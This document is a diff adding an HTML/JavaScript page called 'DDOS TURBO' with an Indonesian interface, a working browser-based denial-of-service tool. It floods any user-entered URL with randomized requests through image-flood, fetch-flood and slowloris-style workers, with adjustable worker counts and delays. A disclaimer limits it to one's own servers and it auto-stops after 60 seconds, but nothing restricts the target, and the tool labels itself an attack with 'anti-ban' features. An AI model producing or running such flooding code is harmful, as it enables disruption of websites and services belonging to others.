@@ -1,0 +1,700 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>💣 DDOS TURBO - STRESS TEST TOOL</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #0a0a0a, #1a1a1a);
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: #fff;
+        }
+        
+        .container {
+            background: rgba(20, 20, 20, 0.95);
+            padding: 30px;
+            border-radius: 20px;
+            width: 95%;
+            max-width: 700px;
+            box-shadow: 0 0 50px rgba(255, 68, 68, 0.3);
+            border: 1px solid #ff4444;
+            backdrop-filter: blur(10px);
+        }
+        
+        h1 {
+            color: #ff4444;
+            text-align: center;
+            margin-bottom: 20px;
+            font-size: 2.5em;
+            text-shadow: 0 0 20px rgba(255, 68, 68, 0.5);
+            letter-spacing: 2px;
+        }
+        
+        .warning-box {
+            background: linear-gradient(135deg, #ff4444, #ff8844);
+            color: white;
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 25px;
+            text-align: center;
+            font-weight: bold;
+            animation: pulse 2s infinite;
+            font-size: 1.1em;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.9; transform: scale(1.02); }
+        }
+        
+        .input-group {
+            margin-bottom: 20px;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #ccc;
+            font-weight: 600;
+            font-size: 1.1em;
+        }
+        
+        input, select {
+            width: 100%;
+            padding: 15px;
+            border-radius: 10px;
+            border: 2px solid #333;
+            background: #222;
+            color: white;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+        
+        input:focus, select:focus {
+            outline: none;
+            border-color: #ff4444;
+            box-shadow: 0 0 15px rgba(255, 68, 68, 0.5);
+        }
+        
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 15px;
+            margin: 25px 0;
+        }
+        
+        .stat-card {
+            background: linear-gradient(135deg, #222, #2a2a2a);
+            padding: 20px 10px;
+            border-radius: 12px;
+            text-align: center;
+            border: 1px solid #333;
+            transition: transform 0.3s;
+        }
+        
+        .stat-card:hover {
+            transform: translateY(-5px);
+            border-color: #ff4444;
+        }
+        
+        .stat-value {
+            font-size: 2.2em;
+            font-weight: bold;
+            color: #ff4444;
+            line-height: 1.2;
+        }
+        
+        .stat-label {
+            color: #aaa;
+            font-size: 0.9em;
+            margin-top: 5px;
+        }
+        
+        .progress-bar {
+            width: 100%;
+            height: 10px;
+            background: #333;
+            border-radius: 5px;
+            margin: 20px 0;
+            overflow: hidden;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #ff4444, #ff8844);
+            width: 0%;
+            transition: width 0.3s;
+        }
+        
+        .button-group {
+            display: grid;
+            grid-template-columns: 2fr 1fr 1fr;
+            gap: 10px;
+            margin: 20px 0;
+        }
+        
+        button {
+            padding: 16px;
+            border: none;
+            border-radius: 10px;
+            font-size: 1.1em;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+        
+        .btn-primary {
+            background: linear-gradient(135deg, #ff4444, #ff8844);
+            color: white;
+        }
+        
+        .btn-primary:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 25px rgba(255, 68, 68, 0.5);
+        }
+        
+        .btn-secondary {
+            background: #333;
+            color: white;
+            border: 1px solid #ff4444;
+        }
+        
+        .btn-secondary:hover {
+            background: #444;
+        }
+        
+        .btn-danger {
+            background: #222;
+            color: #ff4444;
+            border: 1px solid #ff4444;
+        }
+        
+        .btn-danger:hover {
+            background: #2a2a2a;
+        }
+        
+        .log-container {
+            background: #111;
+            border-radius: 10px;
+            padding: 15px;
+            margin-top: 20px;
+            border: 1px solid #333;
+        }
+        
+        .log-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 10px;
+            color: #888;
+        }
+        
+        .log-content {
+            height: 200px;
+            overflow-y: auto;
+            font-family: 'Courier New', monospace;
+            font-size: 13px;
+            line-height: 1.6;
+            background: #0a0a0a;
+            padding: 10px;
+            border-radius: 8px;
+        }
+        
+        .log-entry {
+            color: #0f0;
+            margin: 3px 0;
+            border-bottom: 1px solid #222;
+            padding: 3px 0;
+        }
+        
+        .log-error {
+            color: #ff4444;
+        }
+        
+        .log-warning {
+            color: #ffaa00;
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 25px;
+            color: #666;
+            font-size: 0.9em;
+        }
+        
+        .status-badge {
+            display: inline-block;
+            padding: 5px 10px;
+            border-radius: 5px;
+            font-size: 0.9em;
+            font-weight: bold;
+        }
+        
+        .status-active {
+            background: #ff4444;
+            color: white;
+            animation: blink 1s infinite;
+        }
+        
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.7; }
+        }
+        
+        .config-panel {
+            background: #1a1a1a;
+            border-radius: 10px;
+            padding: 15px;
+            margin: 20px 0;
+            border: 1px solid #333;
+        }
+        
+        .config-title {
+            color: #ff4444;
+            margin-bottom: 15px;
+            font-size: 1.2em;
+        }
+        
+        .config-row {
+            display: grid;
+            grid-template-columns: 1fr 2fr;
+            gap: 10px;
+            margin-bottom: 10px;
+            align-items: center;
+        }
+        
+        .config-row label {
+            margin: 0;
+            font-size: 0.95em;
+        }
+        
+        input[type="range"] {
+            width: 100%;
+            height: 8px;
+            background: #333;
+            border-radius: 4px;
+            -webkit-appearance: none;
+        }
+        
+        input[type="range"]::-webkit-slider-thumb {
+            -webkit-appearance: none;
+            width: 20px;
+            height: 20px;
+            background: #ff4444;
+            border-radius: 50%;
+            cursor: pointer;
+        }
+        
+        .method-badge {
+            display: inline-block;
+            padding: 3px 8px;
+            background: #333;
+            border-radius: 12px;
+            font-size: 0.8em;
+            margin: 2px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>💥 DDOS TURBO</h1>
+        
+        <div class="warning-box">
+            ⚡ UNTUK STRESS TEST SERVER SENDIRI - TANGGUNG JAWAB PENGGUNA ⚡
+        </div>
+        
+        <div class="input-group">
+            <label>🎯 TARGET URL</label>
+            <input type="url" id="target" placeholder="https://server-anda.com" value="http://localhost">
+        </div>
+        
+        <div class="config-panel">
+            <div class="config-title">⚙️ KONFIGURASI SERANGAN</div>
+            
+            <div class="config-row">
+                <label>Metode:</label>
+                <select id="method">
+                    <option value="IMAGE">📸 Image Flood (Paling Cepat)</option>
+                    <option value="FETCH">🌐 Fetch Flood (Standard)</option>
+                    <option value="BOTH" selected>💢 Kombinasi (MAX POWER)</option>
+                    <option value="SLOW">🐌 Slowloris Style</option>
+                </select>
+            </div>
+            
+            <div class="config-row">
+                <label>Intensitas:</label>
+                <input type="range" id="intensity" min="1" max="100" value="80">
+            </div>
+            
+            <div class="config-row">
+                <label>Worker:</label>
+                <input type="range" id="workers" min="1" max="50" value="20">
+            </div>
+            
+            <div class="config-row">
+                <label>Delay (ms):</label>
+                <input type="range" id="delay" min="0" max="100" value="10">
+            </div>
+        </div>
+        
+        <div class="stats-grid">
+            <div class="stat-card">
+                <div class="stat-value" id="sentCount">0</div>
+                <div class="stat-label">Terkirim</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-value" id="successCount">0</div>
+                <div class="stat-label">Sukses</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-value" id="failedCount">0</div>
+                <div class="stat-label">Gagal</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-value" id="rps">0</div>
+                <div class="stat-label">Req/dtk</div>
+            </div>
+        </div>
+        
+        <div class="progress-bar">
+            <div class="progress-fill" id="progressBar" style="width: 0%;"></div>
+        </div>
+        
+        <div style="display: flex; justify-content: space-between; margin-bottom: 10px;">
+            <span id="timer">00:00</span>
+            <span id="status" class="status-badge">⏸️ SIAP</span>
+        </div>
+        
+        <div class="button-group">
+            <button class="btn-primary" onclick="startAttack()" id="startBtn">🚀 MULAI</button>
+            <button class="btn-secondary" onclick="pauseAttack()" id="pauseBtn" disabled>⏸️ PAUSE</button>
+            <button class="btn-danger" onclick="stopAttack()" id="stopBtn" disabled>⏹️ STOP</button>
+        </div>
+        
+        <div class="log-container">
+            <div class="log-header">
+                <span>📋 ACTIVITY LOG</span>
+                <span onclick="clearLog()" style="cursor: pointer;">🗑️ Bersihkan</span>
+            </div>
+            <div class="log-content" id="log"></div>
+        </div>
+        
+        <div class="footer">
+            <span>🔥 Turbo Mode • Multi-thread • Anti-ban • Testing Only</span>
+        </div>
+    </div>
+
+    <script>
+        // ========== KONFIGURASI ==========
+        let isRunning = false;
+        let isPaused = false;
+        let workers = [];
+        let stats = {
+            sent: 0,
+            success: 0,
+            failed: 0,
+            startTime: null
+        };
+        
+        let timerInterval = null;
+        let statsInterval = null;
+        
+        // DOM Elements
+        const targetInput = document.getElementById('target');
+        const methodSelect = document.getElementById('method');
+        const intensitySlider = document.getElementById('intensity');
+        const workersSlider = document.getElementById('workers');
+        const delaySlider = document.getElementById('delay');
+        
+        // ========== LOGGING ==========
+        function addLog(message, type = 'info') {
+            const logDiv = document.getElementById('log');
+            const entry = document.createElement('div');
+            
+            const time = new Date().toLocaleTimeString('id-ID', { hour12: false });
+            
+            let className = 'log-entry';
+            if (type === 'error') className += ' log-error';
+            if (type === 'warning') className += ' log-warning';
+            
+            entry.className = className;
+            entry.textContent = `[${time}] ${message}`;
+            
+            logDiv.appendChild(entry);
+            logDiv.scrollTop = logDiv.scrollHeight;
+            
+            // Batasi log
+            while (logDiv.children.length > 100) {
+                logDiv.removeChild(logDiv.children[0]);
+            }
+        }
+        
+        // ========== CLEAR LOG ==========
+        function clearLog() {
+            document.getElementById('log').innerHTML = '';
+        }
+        
+        // ========== UPDATE STATS ==========
+        function updateStats() {
+            document.getElementById('sentCount').textContent = stats.sent;
+            document.getElementById('successCount').textContent = stats.success;
+            document.getElementById('failedCount').textContent = stats.failed;
+            
+            if (stats.startTime) {
+                const elapsed = (Date.now() - stats.startTime) / 1000;
+                const rps = elapsed > 0 ? Math.round(stats.sent / elapsed) : 0;
+                document.getElementById('rps').textContent = rps;
+                
+                // Progress bar
+                const progress = (elapsed / 60) * 100; // Asumsi 60 detik max
+                document.getElementById('progressBar').style.width = Math.min(progress, 100) + '%';
+                
+                // Timer
+                const mins = Math.floor(elapsed / 60);
+                const secs = Math.floor(elapsed % 60);
+                document.getElementById('timer').textContent = 
+                    `${mins.toString().padStart(2, '0')}:${secs.toString().padStart(2, '0')}`;
+            }
+        }
+        
+        // ========== WORKER FUNCTIONS ==========
+        async function imageFloodWorker(target, intensity, delay) {
+            while (isRunning && !isPaused) {
+                try {
+                    const img = new Image();
+                    const rand = Math.floor(Math.random() * 999999);
+                    img.src = target + '/?' + rand + '=' + Math.random();
+                    
+                    stats.sent++;
+                    
+                    await new Promise(resolve => {
+                        img.onload = () => {
+                            stats.success++;
+                            resolve();
+                        };
+                        img.onerror = () => {
+                            stats.failed++;
+                            resolve();
+                        };
+                    });
+                    
+                    if (delay > 0) {
+                        await new Promise(r => setTimeout(r, delay));
+                    }
+                } catch (e) {
+                    stats.failed++;
+                }
+            }
+        }
+        
+        async function fetchFloodWorker(target, intensity, delay) {
+            const controllers = [];
+            
+            while (isRunning && !isPaused) {
+                try {
+                    const controller = new AbortController();
+                    controllers.push(controller);
+                    
+                    const url = target + '?' + Date.now() + '=' + Math.random();
+                    const response = await fetch(url, {
+                        method: 'GET',
+                        mode: 'no-cors',
+                        signal: controller.signal,
+                        headers: {
+                            'User-Agent': 'Mozilla/5.0',
+                            'Cache-Control': 'no-cache'
+                        }
+                    });
+                    
+                    stats.sent++;
+                    stats.success++;
+                    
+                    if (controllers.length > 100) {
+                        controllers.shift().abort();
+                    }
+                    
+                    if (delay > 0) {
+                        await new Promise(r => setTimeout(r, delay));
+                    }
+                } catch (e) {
+                    stats.failed++;
+                }
+            }
+        }
+        
+        async function slowlorisWorker(target, intensity, delay) {
+            while (isRunning && !isPaused) {
+                try {
+                    // Buat banyak image dengan slow loading
+                    for (let i = 0; i < intensity; i++) {
+                        if (!isRunning || isPaused) break;
+                        
+                        const img = new Image();
+                        img.src = target + '/slow?' + Date.now() + '=' + Math.random();
+                        
+                        stats.sent++;
+                        
+                        // Abort setelah beberapa detik
+                        setTimeout(() => {
+                            img.src = '';
+                            stats.failed++;
+                        }, 30000);
+                    }
+                    
+                    await new Promise(r => setTimeout(r, 1000));
+                    
+                } catch (e) {
+                    stats.failed++;
+                }
+            }
+        }
+        
+        // ========== START ATTACK ==========
+        function startAttack() {
+            const target = targetInput.value;
+            if (!target) {
+                alert('Masukkan target URL!');
+                return;
+            }
+            
+            // Validasi URL
+            if (!target.startsWith('http://') && !target.startsWith('https://')) {
+                alert('URL harus diawali http:// atau https://');
+                return;
+            }
+            
+            // Reset stats
+            isRunning = true;
+            isPaused = false;
+            stats = {
+                sent: 0,
+                success: 0,
+                failed: 0,
+                startTime: Date.now()
+            };
+            workers = [];
+            
+            // Get config
+            const method = methodSelect.value;
+            const intensity = parseInt(intensitySlider.value);
+            const workerCount = parseInt(workersSlider.value);
+            const delay = parseInt(delaySlider.value);
+            
+            // Update UI
+            document.getElementById('startBtn').disabled = true;
+            document.getElementById('pauseBtn').disabled = false;
+            document.getElementById('stopBtn').disabled = false;
+            document.getElementById('status').textContent = '🔥 SERANGAN AKTIF';
+            document.getElementById('status').className = 'status-badge status-active';
+            
+            addLog(`🚀 SERANGAN DIMULAI ke ${target}`);
+            addLog(`📊 Konfigurasi: Metode=${method}, Worker=${workerCount}, Delay=${delay}ms`);
+            
+            // Start workers sesuai metode
+            for (let i = 0; i < workerCount; i++) {
+                let worker;
+                if (method === 'IMAGE') {
+                    worker = imageFloodWorker(target, intensity, delay);
+                } else if (method === 'FETCH') {
+                    worker = fetchFloodWorker(target, intensity, delay);
+                } else if (method === 'SLOW') {
+                    worker = slowlorisWorker(target, intensity, delay);
+                } else if (method === 'BOTH') {
+                    // Random pilih
+                    if (i % 2 === 0) {
+                        worker = imageFloodWorker(target, intensity, delay);
+                    } else {
+                        worker = fetchFloodWorker(target, intensity, delay);
+                    }
+                }
+                workers.push(worker);
+            }
+            
+            // Start stats updater
+            statsInterval = setInterval(updateStats, 200);
+            
+            // Auto-stop setelah 60 detik
+            setTimeout(() => {
+                if (isRunning) {
+                    stopAttack();
+                    addLog('⏱️ Auto-stop setelah 60 detik', 'warning');
+                }
+            }, 60000);
+        }
+        
+        // ========== PAUSE ATTACK ==========
+        function pauseAttack() {
+            isPaused = !isPaused;
+            const pauseBtn = document.getElementById('pauseBtn');
+            
+            if (isPaused) {
+                pauseBtn.textContent = '▶️ LANJUT';
+                pauseBtn.className = 'btn-secondary';
+                document.getElementById('status').textContent = '⏸️ DI-PAUSE';
+                addLog('⏸️ Serangan di-pause', 'warning');
+            } else {
+                pauseBtn.textContent = '⏸️ PAUSE';
+                pauseBtn.className = 'btn-secondary';
+                document.getElementById('status').textContent = '🔥 SERANGAN AKTIF';
+                addLog('▶️ Serangan dilanjutkan', 'info');
+            }
+        }
+        
+        // ========== STOP ATTACK ==========
+        function stopAttack() {
+            isRunning = false;
+            isPaused = false;
+            
+            // Bersihkan interval
+            clearInterval(statsInterval);
+            
+            // Update UI
+            document.getElementById('startBtn').disabled = false;
+            document.getElementById('pauseBtn').disabled = true;
+            document.getElementById('stopBtn').disabled = true;
+            document.getElementById('pauseBtn').textContent = '⏸️ PAUSE';
+            document.getElementById('status').textContent = '⏹️ DIHENTIKAN';
+            document.getElementById('status').className = 'status-badge';
+            
+            const elapsed = ((Date.now() - stats.startTime) / 1000).toFixed(1);
+            addLog(`⏹️ Serangan dihentikan setelah ${elapsed} detik`);
+            addLog(`📊 Total: ${stats.sent} request (Sukses: ${stats.success}, Gagal: ${stats.failed})`, 'info');
+        }
+        
+        // ========== DISPLAY CONFIG VALUES ==========
+        document.getElementById('intensity').addEventListener('input', (e) => {
+            document.querySelectorAll('.config-row label')[1].innerHTML = `Intensitas: ${e.target.value}`;
+        });
+        
+        document.getElementById('workers').addEventListener('input', (e) => {
+            document.querySelectorAll('.config-row label')[2].innerHTML = `Worker: ${e.target.value}`;
+        });
+        
+        document.getElementById('delay').addEventListener('input', (e) => {
+            document.querySelectorAll('.config-row label')[3].innerHTML = `Delay: ${e.target.value}ms`;
+        });
+        
+        // ========== INIT ==========
+        addLog('🟢 DDOS Turbo siap digunakan');
+        addLog('⚠️ GUNAKAN UNTUK TESTING SERVER SENDIRI', 'warning');
+        
+        // Cek browser support
+        if (!window.Worker && !window.fetch) {
+            addLog('❌ Browser ini kurang mendukung!', 'error');
+        }
+    </script>
+</body>
+</html>
